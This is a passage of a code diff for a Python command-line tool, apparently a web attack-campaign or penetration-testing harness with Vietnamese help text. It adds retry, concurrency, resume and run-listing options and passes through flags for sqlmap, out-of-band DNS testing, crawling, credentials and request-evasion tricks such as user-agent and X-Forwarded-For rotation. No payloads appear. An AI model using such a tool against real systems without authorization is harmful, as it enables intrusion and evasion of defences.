+        help="Số case chạy song song (thread pool, tối đa 10; 1 = tuần tự như cũ).",
+    )
+    parser.add_argument(
+        "--retries",
+        type=int,
+        default=0,
+        help="Số lần gửi lại mỗi request khi lỗi mạng hoặc 429/5xx (backoff hàm mũ 0.5s→5s).",
+    )
+    parser.add_argument(
+        "--retry-backoff",
+        type=float,
+        default=0.5,
+        help="Độ trễ cơ sở (giây) cho retry backoff.",
+    )
+    parser.add_argument(
+        "--resume",
+        default=None,
+        help="Resume run cũ: chạy tiếp chỉ các case chưa có kết quả (vd --resume a1b2c3d4e5f6).",
+    )
+    parser.add_argument(
+        "--list-runs",
+        action="store_true",
+        default=False,
+        help="Liệt kê các run đã lưu trong store (artifacts/runs.db) rồi thoát.",
     )
     return parser
 
 
 def main(args: list[str] | None = None) -> int:
-    """CLI Entrypoint."""
     parser = build_arg_parser()
     parsed = parser.parse_args(args)
+
+    if parsed.list_runs:
+        store_path = Path(parsed.output).parent / "runs.db"
+        store = RunStore(store_path)
+        try:
+            runs = store.list_runs()
+        finally:
+            store.close()
+        if not runs:
+            print(f"Chưa có run nào trong store {store_path}")
+        else:
+            print(f"Runs đã lưu trong {store_path}:")
+            for r in runs:
+                print(
+                    f"  {r['run_id']}  {r['started_at']}  {r['campaign']}/{r['mode']}  "
+                    f"{r['n_results']} kết quả  target={r['target_url']}"
+                    + (f"  (resume từ {r['resumed_from']})" if r["resumed_from"] else "")
+                )
+        return 0
 
     try:
         run_campaign(
@@ -955,6 +1889,40 @@ def main(args: list[str] | None = None) -> int:
             surface=parsed.surface,
             model=parsed.model,
             quiet=parsed.quiet,
+            chain_mode=parsed.chain,
+            chain_length=parsed.chain_length,
+            rotate_ua=parsed.rotate_ua,
+            jitter_ms=parsed.jitter_ms,
+            xff_rotate=parsed.xff_rotate,
+            blind=parsed.blind,
+            blind_delay=parsed.blind_delay,
+            oob=parsed.oob,
+            oob_timeout=parsed.oob_timeout,
+            oob_dns_domain=parsed.oob_dns_domain,
+            oob_dns_port=parsed.oob_dns_port,
+            oob_dns_host=parsed.oob_dns_host,
+            logic=parsed.logic,
+            logic_tests=parsed.logic_tests,
+            logic_token=parsed.logic_token,
+            logic_concurrency=parsed.logic_concurrency,
+            auth_login=parsed.auth_login,
+            auth_user=parsed.auth_user,
+            auth_pass=parsed.auth_pass,
+            auth_token=parsed.auth_token,
+            payload_variants=parsed.payload_variants,
+            sqlmap=parsed.sqlmap,
+            sqlmap_url=parsed.sqlmap_url,
+            sqlmap_max_cases=parsed.sqlmap_max_cases,
+            sqlmap_timeout=parsed.sqlmap_timeout,
+            sqlmap_user=parsed.sqlmap_user,
+            sqlmap_password=parsed.sqlmap_password,
+            crawl=parsed.crawl,
+            crawl_max_pages=parsed.crawl_max_pages,
+            crawl_max_depth=parsed.crawl_max_depth,
+            concurrency=parsed.concurrency,
+            retries=parsed.retries,
+            retry_backoff=parsed.retry_backoff,
+            resume=parsed.resume,
         )
         return 0
     except Exception as exc:
